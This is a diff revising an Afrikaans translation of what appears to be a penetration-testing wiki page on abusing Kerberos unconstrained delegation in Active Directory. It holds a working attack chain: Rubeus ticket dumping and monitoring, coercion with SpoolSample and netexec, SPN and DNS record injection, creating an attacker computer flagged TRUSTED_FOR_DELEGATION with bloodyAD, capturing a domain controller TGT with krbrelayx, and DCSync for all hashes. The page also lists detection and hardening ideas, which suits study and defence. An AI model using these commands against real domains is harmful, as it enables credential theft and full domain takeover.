@@ -1,14 +1,14 @@
-# Onbeperkte delegering
+# <span class="translation-source-anchor" id="unconstrained-delegation"></span>Onbeperkte delegering
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Onbeperkte delegering
+## <span class="translation-source-anchor" id="unconstrained-delegation-1"></span>Onbeperkte delegering
 
-Dit is ’n kenmerk wat ’n Domain Administrator aan enige **Computer** binne die domein kan toeken. Dan sal ’n **kopie van die TGT** van ’n **user** elke keer wanneer die user by die Computer **aanmeld**, **binne die TGS gestuur word** wat deur die DC verskaf word, en **in die geheue in LSASS gestoor word**. As jy dus Administrator-regte op die masjien het, sal jy die tickets kan **dump en die users kan naboots** op enige masjien.
+Dit is ’n kenmerk wat ’n domeinadministrateur vir enige **rekenaar** binne die domein kan instel. Wanneer ’n **gebruiker ook al by die rekenaar aanmeld** , word ’n **kopie van die TGT** van daardie gebruiker **binne die TGS gestuur** wat deur die DC verskaf word, **en in die geheue in LSASS gestoor**. As jy dus administrateurvoorregte op die masjien het, sal jy **die kaartjies kan aflaai en jou as die gebruikers kan voordoen** op enige masjien.
 
-As ’n domain admin dus by ’n Computer aanmeld waarop die kenmerk "Unconstrained Delegation" geaktiveer is, en jy plaaslike admin-regte op daardie masjien het, sal jy die ticket kan dump en die Domain Admin enige plek kan naboots (domain privesc).
+As ’n domeinadministrateur dus by ’n rekenaar aanmeld waarop die kenmerk "Onbeperkte delegering" geaktiveer is, en jy plaaslike administrateurvoorregte op daardie masjien het, sal jy die kaartjie kan aflaai en jou enige plek as die domeinadministrateur kan voordoen (voorregte-eskalasie binne die domein).
 
-Jy kan **Computer-objekte met hierdie kenmerk vind** deur na te gaan of die [userAccountControl](<https://msdn.microsoft.com/en-us/library/ms680832(v=vs.85).aspx>)-kenmerk [ADS_UF_TRUSTED_FOR_DELEGATION](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>) bevat. Jy kan dit met ’n LDAP-filter van ‘(userAccountControl:1.2.840.113556.1.4.803:=524288)’ doen; dit is wat powerview doen:
+Jy kan **rekenaarobjekte met hierdie kenmerk vind** deur na te gaan of die [userAccountControl](<https://msdn.microsoft.com/en-us/library/ms680832(v=vs.85).aspx>)-kenmerk [ADS_UF_TRUSTED_FOR_DELEGATION](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>) bevat. Jy kan dit doen met ’n LDAP-filter van ‘(userAccountControl:1.2.840.113556.1.4.803:=524288)’, wat is wat powerview doen:
 
 ```bash
 # List unconstrained computers
@@ -32,43 +32,43 @@ Rubeus.exe dump
 Rubeus.exe monitor /interval:10 [/filteruser:<username>] #Check every 10s for new TGTs
 ```
 
-Laai die ticket van Administrator (of die slagoffergebruiker) in die geheue met **Mimikatz** of **Rubeus vir ’n** [**Pass the Ticket**](pass-the-ticket.md)**.**\
+Laai die kaartjie van Administrator (of die slagoffergebruiker) met **Mimikatz** in die geheue, of **Rubeus om ’n** [**kaartjie deur te gee**](pass-the-ticket.md).\
 Meer inligting: [https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/](https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/)<sup>[[2]](#references)</sup>\
-[**Meer inligting oor Unconstrained delegation in ired.team.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)<sup>[[2]](#references)[[3]](#references)</sup>
+[**Meer inligting oor onbeperkte delegering by ired.team.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)<sup>[[2]](#references)[[3]](#references)</sup>
 
-### **Force Authentication**
+### <span class="translation-source-anchor" id="force-authentication"></span>**Dwing verifikasie af**
 
-As ’n aanvaller ’n rekenaar wat vir "Unconstrained Delegation" toegelaat word, kan **kompromitteer**, kan hy ’n **Print server** **mislei** om outomaties daarteen aan te meld en ’n **TGT** in die bediener se geheue te stoor.\
-Die aanvaller kan dan ’n **Pass the Ticket attack uitvoer om die gebruiker** van die Print server-rekenaarrekening na te boots.
+As ’n aanvaller in staat is om **’n rekenaar wat vir "Onbeperkte Delegering" toegelaat word, te kompromitteer**, hy kon ’n **drukbediener** **om die bos lei** om **outomaties daarteen aan te meld** en sodoende **’n TGT te stoor** in die bediener se geheue.\
+Die aanvaller kan dan ’n **kaartjie-deurgee-aanval uitvoer om hom as** die drukbediener se gebruikerrekening voor te doen.
 
-Om ’n print server teen enige masjien te laat aanmeld, kan jy [**SpoolSample**](https://github.com/leechristensen/SpoolSample) gebruik:
+Om ’n drukbediener by enige masjien te laat aanmeld, kan jy [**SpoolSample**](https://github.com/leechristensen/SpoolSample) gebruik:
 
 ```bash
 .\SpoolSample.exe <printmachine> <unconstrinedmachine>
 ```
 
-As die TGT van ’n domain controller afkomstig is, kan jy ’n [**DCSync attack**](acl-persistence-abuse/index.html#dcsync) uitvoer en al die hashes van die DC verkry.\
+As die TGT van ’n domeinbeheerder afkomstig is, kan jy ’n [**DCSync-aanval**](acl-persistence-abuse/index.html#dcsync) uitvoer en al die hashes van die DC verkry.\
 [**Meer inligting oor hierdie aanval by ired.team.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)<sup>[[10]](#references)</sup>
 
-Vind hier ander maniere om **’n authentication af te dwing:**
+Vind hier ander maniere om **verifikasie af te dwing:**
 
 
 {{#ref}}
 printers-spooler-service-abuse.md
 {{#endref}}
 
-Enige ander coercion primitive wat veroorsaak dat die slagoffer met **Kerberos** by jou unconstrained-delegation-host authenticate, werk ook. In moderne omgewings beteken dit dikwels dat die klassieke PrinterBug-vloei met **PetitPotam**, **DFSCoerce**, **ShadowCoerce**, **MS-EVEN** of **WebClient/WebDAV**-gebaseerde coercion vervang word, afhangende van watter RPC-oppervlak bereikbaar is.
+Enige ander dwangmetode wat veroorsaak dat die slagoffer met **Kerberos** by jou gasheer met onbeperkte delegering verifieer, werk ook. In moderne omgewings beteken dit dikwels dat die klassieke PrinterBug-vloeiproses vervang word deur **PetitPotam**, **DFSCoerce**, **ShadowCoerce**, **MS-EVEN** of dwangmetodes wat op **WebClient/WebDAV** gebaseer is, afhangend van watter RPC-koppelvlak bereikbaar is.
 
-### Misbruik van ’n user/service account met unconstrained delegation
+### <span class="translation-source-anchor" id="abusing-a-userservice-account-with-unconstrained-delegation"></span>Misbruik van ’n gebruiker-/diensrekening met onbeperkte delegering
 
-Unconstrained delegation is **nie beperk tot computer-objekte nie**. ’n **user/service account** kan ook as `TRUSTED_FOR_DELEGATION` gekonfigureer word. In daardie scenario is die praktiese vereiste dat die rekening Kerberos-service tickets moet ontvang vir ’n **SPN wat dit besit**.
+Onbeperkte delegering is **nie beperk tot rekenaarobjekte nie**. ’n **gebruiker-/diensrekening** kan ook as `TRUSTED_FOR_DELEGATION` opgestel word. In daardie geval is die praktiese vereiste dat die rekening Kerberos-dienstekaartjies moet ontvang vir ’n **SPN wat dit besit**.
 
-Dit lei tot 2 baie algemene offensiewe roetes:
+Dit lei tot 2 baie algemene aanvalspaaie:
 
-1. Jy kompromitteer die wagwoord/hash van die unconstrained-delegation-**user account**, en **voeg dan ’n SPN** by daardie selfde rekening.
-2. Die rekening het reeds een of meer SPN’s, maar een daarvan wys na ’n **verouderde/gedekommissioneerde gasheernaam**; om die ontbrekende **DNS A-record** te herskep, is genoeg om die authentication-vloei te kaap sonder om die SPN-stel te wysig.<sup>[[8]](#references)</sup>
+1. Jy kompromitteer die wagwoord/hash van die **gebruikersrekening** met onbeperkte delegering, en **voeg dan ’n SPN by** dieselfde rekening.
+2. Die rekening het reeds een of meer SPN’e, maar een daarvan verwys na ’n **verouderde/ontmantelde gasheernaam**; dit is genoeg om die ontbrekende **DNS A-rekord** te herskep en sodoende die verifikasiestroom te kaap sonder om die SPN-stel te wysig.<sup>[[8]](#references)</sup>
 
-Minimale Linux-vloei:
+Minimale Linux-werkvloei:
 
 ```bash
 # 1) Find unconstrained-delegation users and their SPNs
@@ -98,15 +98,15 @@ KRB5CCNAME=DC1\\$@<DOMAIN_FQDN>_krbtgt@<DOMAIN_FQDN>.ccache \
 
 Notes:
 
-- Dit is veral nuttig wanneer die unconstrained principal ’n **diensrekening** is en jy net sy aanmeldbewyse het, nie kode-uitvoering op ’n domeingekoppelde gasheer nie.
-- As die teikengebruiker reeds ’n **verouderde SPN** het, kan dit minder opvallend wees om die ooreenstemmende **DNS-rekord** te herskep as om ’n nuwe SPN in AD te skryf.
-- Onlangse Linux-gesentreerde tradecraft gebruik `addspn.py`, `dnstool.py`, `krbrelayx.py` en een coercion-primitief; jy hoef nie ’n Windows-gasheer aan te raak om die ketting te voltooi nie.
+- Dit is veral nuttig wanneer die onbeperkte hoofobjek ’n **diensrekening** is en jy net die aanmeldbesonderhede daarvan het, nie kode-uitvoering op ’n domeingekoppelde gasheer nie.
+- As die teikengebruiker reeds ’n **verouderde SPN** het, kan dit minder opsigtelik wees om die ooreenstemmende **DNS-rekord** te herskep as om ’n nuwe SPN in AD te skryf.
+- Onlangse Linux-gefokusde aanvalstegnieke gebruik `addspn.py`, `dnstool.py`, `krbrelayx.py` en ’n dwangmeganisme; jy hoef nie ’n Windows-gasheer aan te raak om die ketting te voltooi nie.
 
-### Misbruik van Unconstrained Delegation met ’n rekenaar wat deur die aanvaller geskep is
+### <span class="translation-source-anchor" id="abusing-unconstrained-delegation-with-an-attacker-created-computer"></span>Misbruik van onbeperkte delegering met ’n rekenaar wat deur ’n aanvaller geskep is
 
-Moderne domeine het dikwels `MachineAccountQuota > 0` (standaard 10), wat enige geauthentiseerde principal toelaat om tot N rekenaarobjekte te skep. As jy ook die `SeEnableDelegationPrivilege`-tokenvoorreg (of ekwivalente regte) het, kan jy die nuutgeskepte rekenaar instel om vir unconstrained delegation vertrou te word en inkomende TGT’s van bevoorregte stelsels te oes.<sup>[[1]](#references)</sup>
+Moderne domeine het dikwels `MachineAccountQuota > 0` (standaard 10), wat enige geverifieerde hoofobjek toelaat om tot N rekenaarobjekte te skep. As jy ook die `SeEnableDelegationPrivilege`-tokenreg (of gelykwaardige regte) het, kan jy die nuutgeskepte rekenaar instel om vir onbeperkte delegering vertrou te word en inkomende TGT’s van bevoorregte stelsels oes.<sup>[[1]](#references)</sup>
 
-Vloei op hoë vlak:
+Hoëvlak-vloeiproses:
 
 1) Skep ’n rekenaar wat jy beheer
 
@@ -124,7 +124,7 @@ python3 dnstool.py -u '<DOMAIN>\\<FAKEHOST>$' -p '<Strong.Passw0rd>' \
   -dns-ip <DC_IP> <DC_FQDN>
 ```
 
-3) Aktiveer Unconstrained Delegation op die aanvaller-beheerde rekenaar
+3) Aktiveer onbeperkte delegering op die aanvallerbeheerde rekenaar
 
 ```bash
 # Requires SeEnableDelegationPrivilege (commonly held by domain admins or delegated admins)
@@ -132,9 +132,9 @@ python3 dnstool.py -u '<DOMAIN>\\<FAKEHOST>$' -p '<Strong.Passw0rd>' \
 bloodyAD -d <DOMAIN_FQDN> -u <USER> -p '<PASS>' --host <DC_FQDN> add uac '<FAKEHOST>$' -f TRUSTED_FOR_DELEGATION
 ```
 
-Waarom dit werk: met unconstrained delegation kas die LSA op ’n rekenaar met delegation enabled inkomende TGT’s. As jy ’n DC of bevoorregte bediener mislei om by jou vals host te autentiseer, word sy masjien-TGT gestoor en kan dit uitgevoer word.
+Waarom dit werk: met onbeperkte delegering kas die LSA op ’n rekenaar waarop delegering geaktiveer is, inkomende TGT’s. As jy ’n DC of bevoorregte bediener mislei om by jou vals gasheer te verifieer, word sy masjien-TGT gestoor en kan dit uitgevoer word.
 
-4) Begin krbrelayx in export mode en berei die Kerberos-materiaal voor
+4) Begin krbrelayx in uitvoermodus en berei die Kerberos-materiaal voor
 
 ```bash
 # Older labs often use RC4/NT hashes, but modern domains frequently negotiate AES for machine accounts.
@@ -145,7 +145,7 @@ python3 krbrelayx.py --aesKey <AES256_KEY> -dc-ip <DC_IP>
 python3 krbrelayx.py --krbpass '<Strong.Passw0rd>' --krbsalt '<CASE_SENSITIVE_SALT>' -dc-ip <DC_IP>
 ```
 
-5) Dwing die DC/bedieners om by jou vals gasheer te verifieer
+5) Dwing verifikasie vanaf die DC/bedieners na jou vals gasheer af
 
 ```bash
 # netexec (CME fork) coerce_plus module supports multiple coercion vectors
@@ -160,7 +160,7 @@ Got ticket for DC1$@DOMAIN.TLD [krbtgt@DOMAIN.TLD]
 Saving ticket in DC1$@DOMAIN.TLD_krbtgt@DOMAIN.TLD.ccache
 ```
 
-6) Gebruik die vasgevangde DC-masjien-TGT om DCSync uit te voer
+6) Gebruik die vasgelegde DC-masjien-TGT om DCSync uit te voer
 
 ```bash
 # Create a krb5.conf for the realm (netexec helper)
@@ -178,36 +178,36 @@ KRB5CCNAME=DC1$@DOMAIN.TLD_krbtgt@DOMAIN.TLD.ccache \
 
 Notas en vereistes:
 
-- `MachineAccountQuota > 0` maak dit moontlik om rekenaars sonder spesiale regte te skep; anders het jy uitdruklike regte nodig.
-- Om `TRUSTED_FOR_DELEGATION` op ’n rekenaar te stel, vereis `SeEnableDelegationPrivilege` (of domeinadministrateurregte).
-- Maak seker dat naamresolusie na jou vals gasheer wys (DNS A-rekord), sodat die DC dit via FQDN kan bereik.
-- Forsering vereis ’n geskikte metode (PrinterBug/MS-RPRN, EFSRPC/PetitPotam, DFSCoerce, MS-EVEN, ens.). Deaktiveer hierdie metodes op DC’s indien moontlik.
-- As die slagofferrekening gemerk is as **"Account is sensitive and cannot be delegated"** of ’n lid van **Protected Users** is, sal die aangestuurde TGT nie by die diensticket ingesluit word nie; dus sal hierdie ketting nie ’n herbruikbare TGT oplewer nie.<sup>[[9]](#references)</sup>
-- As **Credential Guard** op die verifiërende kliënt/bediener geaktiveer is, blokkeer Windows **Kerberos unconstrained delegation**, wat kan veroorsaak dat andersins geldige forseringsmetodes vanuit die operateur se perspektief misluk.
+- `MachineAccountQuota > 0` maak dit moontlik om rekenaars sonder voorregte te skep; anders het jy uitdruklike regte nodig.
+- Om `TRUSTED_FOR_DELEGATION` op ’n rekenaar in te stel, vereis `SeEnableDelegationPrivilege` (of domeinadministrateurregte).
+- Maak seker dat naamresolusie na jou vals gasheer werk (DNS A-rekord), sodat die DC dit met sy FQDN kan bereik.
+- Dwang vereis ’n geskikte vektor (PrinterBug/MS-RPRN, EFSRPC/PetitPotam, DFSCoerce, MS-EVEN, ens.). Deaktiveer dit indien moontlik op DC’s.
+- As die slagofferrekening gemerk is as **"Rekening is sensitief en kan nie gedelegeer word nie"** of ’n lid van **Beskermde gebruikers** is, sal die aangestuurde TGT nie by die dienstkaartjie ingesluit word nie, en daarom sal hierdie ketting nie ’n herbruikbare TGT oplewer nie.<sup>[[9]](#references)</sup>
+- As **Credential Guard** op die verifiërende kliënt/bediener geaktiveer is, blokkeer Windows **Kerberos-onbeperkte delegering**, wat kan veroorsaak dat andersins geldige dwangroetes vanuit ’n operateur se perspektief misluk.
 
-Opsporings- en verhardingsidees:
+Idees vir opsporing en verharding:
 
-- Stel waarskuwings op vir Event ID 4741 (rekenaarrekening geskep) en 4742/4738 (rekenaar-/gebruikerrekening verander) wanneer UAC `TRUSTED_FOR_DELEGATION` gestel word.
+- Stel ’n waarskuwing in vir Gebeurtenis-ID 4741 (rekenaarrekening geskep) en 4742/4738 (rekenaar-/gebruikerrekening verander) wanneer UAC `TRUSTED_FOR_DELEGATION` gestel is.
 - Monitor vir ongewone DNS A-rekordtoevoegings in die domeinsone.
-- Hou dop vir toenames in 4768/4769 vanaf onverwagte gashere en DC-verifikasies na gashere wat nie DC’s is nie.
-- Beperk `SeEnableDelegationPrivilege` tot ’n minimale stel, stel `MachineAccountQuota=0` waar haalbaar, en deaktiveer Print Spooler op DC’s. Dwing LDAP signing en channel binding af.
+- Let op vir toenames in 4768/4769 vanaf onverwagte gashere en DC-verifikasies na nie-DC-gashere.
+- Beperk `SeEnableDelegationPrivilege` tot ’n minimum stel, stel `MachineAccountQuota=0` waar haalbaar, en deaktiveer Print Spooler op DC’s. Dwing LDAP-ondertekening en kanaalbinding af.
 
-### Versagting
+### <span class="translation-source-anchor" id="mitigation"></span>Versagting
 
-- Beperk DA/Admin-aanmeldings tot spesifieke dienste.
-- Stel "Account is sensitive and cannot be delegated" vir bevoorregte rekeninge.
+- Beperk DA-/Admin-aanmeldings tot spesifieke dienste
+- Stel "Rekening is sensitief en kan nie gedelegeer word nie" vir bevoorregte rekeninge.
 
 ## <span class="translation-source-anchor" id="references"></span>Verwysings
 
-- [1] [HTB: Delegate — SYSVOL-bewyse → Targeted Kerberoast → Unconstrained Delegation → DCSync na DA](https://0xdf.gitlab.io/2025/09/12/htb-delegate.html)
+- [1] [HTB: Delegate — SYSVOL-geloofsbriewe → Geteikende Kerberoast → Onbeperkte delegering → DCSync na DA](https://0xdf.gitlab.io/2025/09/12/htb-delegate.html)
 - [2] [harmj0y – S4U2Pwnage](https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/)
-- [3] [ired.team – Domein-kompromittering via onbeperkte delegasie](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)
+- [3] [ired.team – Domeinkompromittering via onbeperkte delegering](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)
 - [4] [krbrelayx](https://github.com/dirkjanm/krbrelayx)
 - [5] [Impacket addcomputer.py](https://github.com/fortra/impacket)
 - [6] [BloodyAD](https://github.com/CravateRouge/bloodyAD)
 - [7] [netexec (CME-vurk)](https://github.com/Pennyw0rth/NetExec)
-- [8] [Praetorian – Unconstrained Delegation in Active Directory](https://www.praetorian.com/blog/unconstrained-delegation-active-directory/)
+- [8] [Praetorian – Onbeperkte delegering in Active Directory](https://www.praetorian.com/blog/unconstrained-delegation-active-directory/)
 - [9] [Microsoft Learn – Sekuriteitsgroep Protected Users](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/protected-users-security-group)
-- [10] [ired.team – Domein-kompromittering via DC-printbediener en Kerberos-delegasie](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)
+- [10] [ired.team – Domeinkompromittering via DC-drukbediener en Kerberos-delegering](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)
 
 {{#include ../../banners/hacktricks-training.md}}
